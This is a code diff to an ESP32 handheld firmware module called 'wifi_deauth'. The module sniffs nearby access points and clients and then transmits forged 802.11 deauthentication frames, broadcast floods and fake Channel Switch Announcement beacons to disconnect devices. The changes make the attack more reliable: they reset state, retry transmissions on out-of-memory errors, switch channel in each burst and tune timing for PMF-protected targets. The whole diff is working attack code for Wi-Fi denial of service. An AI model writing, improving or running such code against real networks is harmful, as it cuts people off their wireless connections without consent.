@@ -12,7 +12,7 @@ wifi_config_t ap_config;
 
 const uint8_t BROADCAST[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
 
-uint8_t deauthFrame[26] = {
+const uint8_t DEAUTH_TMPL[26] = {
 	0xc0, 0x00, 0x3a, 0x01,                // Frame control (Deauth), duration
 	0xff, 0xff, 0xff, 0xff, 0xff, 0xff,    // Dest Mac
 	0x00, 0x00, 0x00, 0x00, 0x00, 0x00,    // Src Mac
@@ -21,6 +21,7 @@ uint8_t deauthFrame[26] = {
 	0x07, 0x00                             // Reason code 7 = class 3 frame from nonassociated sta
 };
 
+uint8_t deauthFrame[26];
 uint16_t seqNum = 0x0100;
 enum { MAX_APS = 24, MAX_CLIENTS = 16, CLIENT_TTL_MS = 30000 };
 
@@ -56,13 +57,45 @@ bool attacking = false;
 uint32_t lastBurst = 0;
 volatile uint16_t apEcho = 0;
 volatile uint16_t txErr = 0;
+volatile uint16_t txErrNoMem = 0;
+volatile esp_err_t lastTxErr = ESP_OK;
 int mode = 0;
+uint8_t curCh = 0;
+uint8_t csaFrame[96];
 enum { MODE_D7, MODE_D6, MODE_FLOOD, MODE_CSA, MODE_COUNT };
 const char* modeName(int m) {
 	return m == MODE_D7 ? "deauth r7" : m == MODE_D6 ? "deauth r6" :
 	       m == MODE_FLOOD ? "flood" : "CSA";
 }
 portMUX_TYPE clientMux = portMUX_INITIALIZER_UNLOCKED;
+
+void resetState() {
+	cfg = WIFI_INIT_CONFIG_DEFAULT();
+	memset(&ap_config, 0, sizeof(ap_config));
+
+	memcpy(deauthFrame, DEAUTH_TMPL, sizeof(deauthFrame));
+	seqNum = 0x0100;
+	memset(csaFrame, 0, sizeof(csaFrame));
+
+	memset(aps, 0, sizeof(aps));
+	memset(clients, 0, sizeof(clients));
+	memset(targetMac, 0, sizeof(targetMac));
+	apCount = 0;
+	apIndex = 0;
+	clientCount = 0;
+	sel = 0;
+
+	screen = SCR_AP;
+	mode = MODE_D7;
+	sniffing = false;
+	attacking = false;
+	lastBurst = 0;
+	apEcho = 0;
+	txErr = 0;
+	txErrNoMem = 0;
+	lastTxErr = ESP_OK;
+	curCh = 0;
+}
 
 const char* auth_name(wifi_auth_mode_t m) {
   switch (m) {
@@ -105,8 +138,6 @@ uint8_t pmfFromRsn(const uint8_t* ies, int len) {
 	return 0;
 }
 
-uint8_t curCh = 0;
-
 void changeChannel(int ch) {
 	if (ch == curCh) return;
 	esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
@@ -115,9 +146,15 @@ void changeChannel(int ch) {
 }
 
 bool txRaw(const uint8_t* f, int len) {
-	for (int t = 0; t < 3; t++) {
-		if (esp_wifi_80211_tx(WIFI_IF_AP, f, len, false) == ESP_OK) return true;
-		delayMicroseconds(300);
+	esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, f, len, false);
+	if (err == ESP_OK) return true;
+	lastTxErr = err;
+	if (err == ESP_ERR_NO_MEM) {
+		txErrNoMem++;
+		vTaskDelay(pdMS_TO_TICKS(2));
+		err = esp_wifi_80211_tx(WIFI_IF_AP, f, len, false);
+		if (err == ESP_OK) return true;
+		lastTxErr = err;
 	}
 	txErr++;
 	return false;
@@ -151,9 +188,11 @@ void snifferCb(void* buf, wifi_promiscuous_pkt_type_t type) {
 	if (memcmp(sta, bssid, 6) == 0) return;
 
 	// did the AP echo our forged kick back to the client?
-	if (ftype == 0 && subtype == 0x0c &&
-	    memcmp(a1, targetMac, 6) == 0 && memcmp(a2, bssid, 6) == 0)
+	if (ftype == 0 && subtype == 0x0c && !(targetMac[0] & 0x01) &&
+		memcmp(a1, targetMac, 6) == 0 && memcmp(a2, bssid, 6) == 0 &&
+		pkt->rx_ctrl.rssi > -85) {
 		apEcho++;
+	}
 
 	uint32_t now = millis();
 
@@ -178,7 +217,8 @@ void snifferCb(void* buf, wifi_promiscuous_pkt_type_t type) {
 
 	if (ftype == 0 && (subtype == 0x00 || subtype == 0x02)) {
 		int bodyLen = (int)pkt->rx_ctrl.sig_len - 28 - 4;
-		if (bodyLen > 0) clients[slot].pmf = pmfFromRsn(f + 28, bodyLen);
+		if (bodyLen > 0 && (size_t)(28 + bodyLen) <= sizeof(pkt->payload))
+			clients[slot].pmf = pmfFromRsn(f + 28, bodyLen);
 	}
 	portEXIT_CRITICAL(&clientMux);
 }
@@ -209,7 +249,6 @@ void stamp() {
 }
 
 void sendDeauthToClient(const uint8_t *bssid, const uint8_t *sta, uint8_t ch) {
-	changeChannel(ch);
 	memcpy(&deauthFrame[4],  sta,   6);
 	memcpy(&deauthFrame[10], bssid, 6);
 	memcpy(&deauthFrame[16], bssid, 6);
@@ -219,15 +258,12 @@ void sendDeauthToClient(const uint8_t *bssid, const uint8_t *sta, uint8_t ch) {
 }
 
 void sendDeauthToAp(const uint8_t *bssid, const uint8_t *sta, uint8_t ch) {
-	changeChannel(ch);
 	memcpy(&deauthFrame[4],  bssid, 6);
 	memcpy(&deauthFrame[10], sta,   6);
 	memcpy(&deauthFrame[16], bssid,   6);
 	stamp();
 	txRaw(deauthFrame, 26);
 }
-
-uint8_t csaFrame[96];
 
 int buildBeacon(const Ap& ap, uint8_t onCh, uint8_t csaTo) {
 	int i = 0;
@@ -267,14 +303,7 @@ void sendCsa(const Ap& ap) {
 }
 
 void begin(Adafruit_SSD1306 &display){
-	apCount = 0;
-	apIndex = 0;
-	clientCount = 0;
-	sel = 0;
-	screen = SCR_AP;
-	sniffing = false;
-	attacking = false;
-	apEcho = 0;
+	resetState();
 	display.clearDisplay();
 	display.setTextSize(1);
 	display.setTextColor(SSD1306_WHITE);
@@ -389,12 +418,12 @@ void tick(Adafruit_SSD1306 &display, int delta, bool enter){
 
 		if (delta != 0) mode = ((mode + delta) % MODE_COUNT + MODE_COUNT) % MODE_COUNT;
 		int reps = mode == MODE_FLOOD ? 4 : ((pmf || (targetMac[0] & 1)) ? 6 : 3);
-		uint32_t iv = mode == MODE_FLOOD ? 40 : mode == MODE_CSA ? 60 : pmf ? 80 : 250;
+		uint32_t iv = mode == MODE_FLOOD ? 40 : mode == MODE_CSA ? 60 : pmf ? 120 : 250;
 
 		macStr(mac, targetMac);
-		display.printf("%s\n%s CH %02d\necho %u err %u\n%s\n\n",
+		display.printf("%s\n%s CH %02d\necho %u err %u (m:%u e:0x%x)\n%s\n\n",
 			mac, attacking ? ">>>" : "...", aps[apIndex].channel,
-			apEcho, txErr, modeName(mode));
+			apEcho, txErr, txErrNoMem, (unsigned)lastTxErr, modeName(mode));
 		display.setTextColor(SSD1306_BLACK, SSD1306_WHITE);
 		display.printf(" %s ", attacking ? "PAUSE" : "RESUME");
 		display.setTextColor(SSD1306_WHITE, SSD1306_BLACK);
@@ -403,6 +432,7 @@ void tick(Adafruit_SSD1306 &display, int delta, bool enter){
 
 		if (attacking && now - lastBurst >= iv) {
 			lastBurst = now;
+			changeChannel(aps[apIndex].channel);
 			deauthFrame[24] = (mode == MODE_D6) ? 6 : 7;
 			if (mode == MODE_CSA) {
 				sendCsa(aps[apIndex]);
@@ -426,6 +456,7 @@ void end(){
 	WiFi.scanDelete();
   WiFi.disconnect(true);
   WiFi.mode(WIFI_OFF);
+	resetState();
 }
 
 const Module wifi_deauth = {
